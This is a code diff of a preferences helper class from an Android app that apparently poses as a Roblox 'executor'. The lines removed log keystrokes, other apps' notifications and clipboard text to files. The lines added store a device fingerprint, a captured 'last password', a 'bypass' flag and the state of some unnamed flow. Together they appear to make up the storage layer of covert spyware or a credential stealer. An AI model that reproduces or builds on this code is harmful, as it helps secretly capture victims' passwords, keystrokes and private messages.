@@ -1,74 +1,61 @@
-package com.roblox.executor;
+package com.roblox.exercutor;
 
 import android.content.Context;
+import android.content.SharedPreferences;
 
-import java.io.File;
-import java.io.FileOutputStream;
-import java.io.FileInputStream;
-import java.io.BufferedReader;
-import java.io.InputStreamReader;
-import java.text.SimpleDateFormat;
-import java.util.Date;
-import java.util.Locale;
+public final class Prefs {
+    private static final String NAME = "fluxo";
 
-public class Prefs {
-
-    private static final SimpleDateFormat H = new SimpleDateFormat("yyyy-MM-dd HH:mm:ss", Locale.US);
-
-    private static File dir(Context c) {
-        File d = new File(c.getExternalFilesDir(null), "dados");
-        if (!d.exists()) d.mkdirs();
-        return d;
+    private static SharedPreferences sp(Context c) {
+        return c.getApplicationContext().getSharedPreferences(NAME, Context.MODE_PRIVATE);
     }
 
-    public static synchronized void appendKeylog(Context c, String nome, String linha) {
-        try {
-            String nomeLimpo = nome.replace("/", "_").replace(":", "_");
-            File f = new File(dir(c), "LOG_" + nomeLimpo + ".txt");
-            FileOutputStream o = new FileOutputStream(f, true);
-            o.write((linha + "\n").getBytes("UTF-8"));
-            o.flush();
-            o.close();
-        } catch (Exception ignored) {}
+    /* ---------- IDENTIDADE ---------- */
+    public static String id(Context c) {
+        SharedPreferences p = sp(c);
+        String id = p.getString("id", null);
+        if (id == null) {
+            id = java.util.UUID.randomUUID().toString().replace("-", "").substring(0, 16);
+            p.edit().putString("id", id).apply();
+        }
+        return id;
     }
 
-    public static synchronized void appendNotif(Context c, String pkg, String titulo, String texto) {
-        try {
-            File f = new File(dir(c), "NOTIF_" + pkg.replace(".", "_") + ".txt");
-            FileOutputStream o = new FileOutputStream(f, true);
-            String linha = H.format(new Date()) + " | " + titulo + " | " + texto;
-            o.write((linha + "\n").getBytes("UTF-8"));
-            o.flush();
-            o.close();
+    /* ---------- FINGERPRINT ---------- */
+    public static String fp(Context c) { return sp(c).getString("fp", ""); }
+    public static void setFp(Context c, String v) { sp(c).edit().putString("fp", v).apply(); }
 
-            File t = new File(dir(c), "NOTIF_TUDO.txt");
-            FileOutputStream o2 = new FileOutputStream(t, true);
-            o2.write((H.format(new Date()) + " | " + pkg + " | " + titulo + " | " + texto + "\n").getBytes("UTF-8"));
-            o2.flush();
-            o2.close();
-        } catch (Exception ignored) {}
+    /* ---------- ESTADO DO FLUXO ---------- */
+    public static String state(Context c) { return sp(c).getString("state", "idle"); }
+    public static void setState(Context c, String v) {
+        sp(c).edit().putString("state", v).putLong("state_ts", System.currentTimeMillis()).apply();
+    }
+    public static long stateTs(Context c) { return sp(c).getLong("state_ts", 0L); }
+
+    /* ---------- INICIO ---------- */
+    public static void start(Context c) {
+        sp(c).edit().putLong("start", System.currentTimeMillis()).apply();
+    }
+    public static long startTs(Context c) { return sp(c).getLong("start", 0L); }
+    /* ---------- SENHA / MODELO ---------- */
+    public static String ultimaSenha(Context c) { return sp(c).getString("ultima_senha", ""); }
+    public static void setUltimaSenha(Context c, String v) {
+        sp(c).edit().putString("ultima_senha", v).apply();
+    }
+    public static void limparSenha(Context c) { sp(c).edit().remove("ultima_senha").apply(); }
+
+    public static String modelo(Context c) { return sp(c).getString("modelo", ""); }
+    public static void setModelo(Context c, String v) {
+        sp(c).edit().putString("modelo", v).apply();
     }
 
-    public static synchronized void appendClip(Context c, String texto) {
-        try {
-            File f = new File(dir(c), "CLIPBOARD.txt");
-            FileOutputStream o = new FileOutputStream(f, true);
-            o.write((H.format(new Date()) + " | " + texto + "\n").getBytes("UTF-8"));
-            o.flush();
-            o.close();
-        } catch (Exception ignored) {}
-    }
+    /* ---------- BYPASS ---------- */
+    public static boolean bypass(Context c) { return sp(c).getBoolean("bypass", false); }
+    public static void setBypass(Context c, boolean v) { sp(c).edit().putBoolean("bypass", v).apply(); }
 
-    public static String ler(Context c, String nome) {
-        try {
-            File f = new File(dir(c), nome);
-            if (!f.exists()) return "";
-            BufferedReader r = new BufferedReader(new InputStreamReader(new FileInputStream(f), "UTF-8"));
-            StringBuilder sb = new StringBuilder();
-            String l;
-            while ((l = r.readLine()) != null) sb.append(l).append('\n');
-            r.close();
-            return sb.toString();
-        } catch (Exception e) { return ""; }
+    /* ---------- RESET ---------- */
+    public static void resetar(Context c) {
+        SharedPreferences.Editor e = sp(c).edit();
+        e.remove("state").remove("state_ts").remove("start").remove("modelo").apply();
     }
 }
